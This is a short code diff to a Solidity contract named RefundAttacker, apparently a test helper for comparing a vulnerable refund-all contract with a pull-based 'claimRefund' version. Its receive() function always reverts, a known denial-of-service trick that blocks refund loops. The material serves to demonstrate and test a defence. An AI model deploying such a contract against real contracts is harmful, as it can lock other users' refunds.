@@ -5,12 +5,21 @@ interface IRefundAll {
     function invest() external payable;
 }
 
+interface ISecureRefund {
+    function invest() external payable;
+    function claimRefund() external;
+}
+
 contract RefundAttacker {
     function invest(address target) external payable {
         IRefundAll(target).invest{value: msg.value}();
     }
 
-    // Refuse volontairement tous les remboursements
+    function claim(address target) external {
+        ISecureRefund(target).claimRefund();
+    }
+
+    // Refuse volontairement tous les remboursements.
     receive() external payable {
         revert("Je refuse le remboursement");
     }
